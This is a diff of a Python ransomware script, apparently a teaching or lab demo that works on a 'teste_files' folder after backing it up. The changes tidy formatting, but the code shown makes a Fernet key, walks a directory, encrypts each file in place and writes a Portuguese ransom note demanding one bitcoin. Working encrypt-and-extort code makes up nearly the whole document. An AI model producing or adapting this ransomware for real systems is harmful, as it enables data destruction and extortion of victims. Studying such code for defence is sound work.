@@ -2,8 +2,8 @@ from cryptography.fernet import Fernet
 import os
 import shutil
 
-#1. Gerar uma chave de criptografia e salvar
 
+# 1. Gerar uma chave de criptografia e salvar
 def gerar_chave():
     if os.path.exists("chave.key"):
         print("A chave já existe. Mantendo a atual.")
@@ -12,11 +12,14 @@ def gerar_chave():
     with open("chave.key", "wb") as chave_file:
         chave_file.write(chave)
 
-#2. Carregar a chave salva
-def carregar_chave():
-    return open("chave.key", "rb").read()
 
-#3. Criptografar um único arquivo
+# 2. Carregar a chave salva
+def carregar_chave():
+    with open("chave.key", "rb") as chave_file:
+        return chave_file.read()
+
+
+# 3. Criptografar um único arquivo
 def criptografar_arquivo(arquivo, chave):
     f = Fernet(chave)
     with open(arquivo, "rb") as file:
@@ -25,7 +28,8 @@ def criptografar_arquivo(arquivo, chave):
     with open(arquivo, "wb") as file:
         file.write(dados_encriptados)
 
-#4. Encontrar arquivos para criptografar
+
+# 4. Encontrar arquivos para criptografar
 def encontrar_arquivos(diretorio):
     lista = []
     for raiz, _, arquivos in os.walk(diretorio):
@@ -35,13 +39,16 @@ def encontrar_arquivos(diretorio):
                 lista.append(caminho)
     return lista
 
-#5. Mensagem de resgate
+
+# 5. Mensagem de resgate
 def criar_mensagem_resgate():
-    with open("LEIA_ISSO.txt", "w") as f:
+    with open("LEIA_ISSO.txt", "w", encoding="utf-8") as f:
         f.write("Seus arquivos foram criptografados!\n")
-        f.write("Envia 1 bitcoin para o endereço x e envie o comprovante!\n")
+        f.write("Envie 1 bitcoin para o endereço x e envie o comprovante!\n")
         f.write("Depois disso, enviaremos a chave para recuperar seus dados!\n")
 
+
+# 6. Backup dos arquivos originais
 def fazer_backup():
     if os.path.exists("teste_files_backup"):
         print("Backup já existe. Mantendo o backup atual.")
@@ -49,7 +56,8 @@ def fazer_backup():
     shutil.copytree("teste_files", "teste_files_backup")
     print("Backup criado em teste_files_backup")
 
-#6. Execução principal
+
+# 7. Execução principal
 def main():
     fazer_backup()
     gerar_chave()
@@ -60,6 +68,6 @@ def main():
     criar_mensagem_resgate()
     print("Ransomware executado! Arquivos criptografados!")
 
+
 if __name__ == "__main__":
     main()
-               
